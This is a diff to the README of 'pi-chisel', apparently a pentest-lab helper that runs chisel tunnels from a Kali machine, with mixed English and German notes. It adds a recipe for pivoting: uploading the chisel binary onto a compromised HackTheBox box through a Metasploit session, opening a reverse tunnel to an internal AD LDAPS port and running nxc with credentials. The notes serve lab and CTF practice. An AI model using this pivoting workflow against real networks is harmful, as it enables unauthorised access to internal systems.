@@ -13,11 +13,20 @@ pi-chisel wraps [chisel](https://github.com/jpillora/chisel) (TCP-over-HTTP)
 behind a **broker daemon that runs on kali**. Tools run on kali against local
 ports; the tunnel carries them into the target network.
 
-## The one rule
+## The one rule — and the detail that bites
 
 **The endpoint is always kali.** Whatever the direction, the port your tools
 connect to (`nxc ldap://127.0.0.1:3891`) is a local listener on **kali**, and
 the daemon that owns the chisel processes also runs on **kali**.
+
+> ⚠️ **`R:`-ports land on KALI, not halo.** Your bash runs on halo. Verify a
+tunnel with `ss -tlnp` / the daemon logs **via `ssh kali-halo`** (or
+`chisel_probe`/`chisel_tunnels {probe:true}`, die im Daemon auf kali laufen) —
+nie „lokal" auf halo prüfen. Und der **`dest`-Host ist kali's tun0/HTB-VPN-IP**
+(`ssh kali-halo 'ip -o -4 addr show dev tun0'`), nicht `192.168.1.200` (LAN)
+und nicht halo. Wenn die Box kann: sie muss kali auf der tun0 erreichen.
+Läuft der chisel-Server auf kali falsch gebunden oder haste ein `dest` mit
+LAN-IP → Box-Timeout, Registry bleibt leer.
 
 ## Two directions, pick by who dials
 
@@ -62,6 +71,31 @@ network kali cannot reach (AD 192.168.100.0/24, …).
 - **`R:socks`** gives a SOCKS5 proxy on kali (e.g. `chisel_connect { tunnels:
   ["R:socks"] }` → `proxychains` for tools that don't take a port).
   `R:socks` needs the server started with socks5 (chisel_serve `socks5: true`).
+
+### Working recipe (verified end-to-end)
+
+Der Weg, der auf einer Dual-Homed-Box (z.B. GN01 → AD) funktioniert hat:
+
+```
+1. chisel_serve { port: 9999 }                       # Server auf KALI
+2. chisel_connect { dest:"http://<KALI-tun0>:9999",  # tun0-IP! (ssh kali-halo 'ip -o -4 addr show dev tun0')
+                    tunnels:["R:6361:192.168.100.1:636"] }   → Command
+3. Auf der Box: chisel-Binary deployen (upload/execute) und den Command starten
+4. chisel_tunnels { probe: true }                    # R:6361 alive=true auf kali
+5. nxc ldaps://127.0.0.1:6361 -u <user> -p '<pass>'
+```
+
+**Versions-Match beim Box-Binary:** der sicherste Trick ist **dasselbe Binary
+für Server & Client** — kali `/usr/bin/chisel` als Server, und genau dieses
+Binary (per `msf_session_upload local_path=/mnt/halo/chisel` oder
+`ssh kali-halo` + Shared Folder) auf der Box als Client. Vermeidet
+default-Profil-/Version-Mismatches zwischen den chisel-Builds.
+
+```bash
+# Binary von kali nach halo (falls nötig), dann in den Shared Folder fürs Target:
+scp dudu@192.168.1.200:/usr/bin/chisel ~/shared/kali/chisel
+# > auf der Box: msf_session_upload local_path=/mnt/halo/chisel  (KALI-Pfad!)
+```
 
 ## Workflow — kali as client (outbound)
 
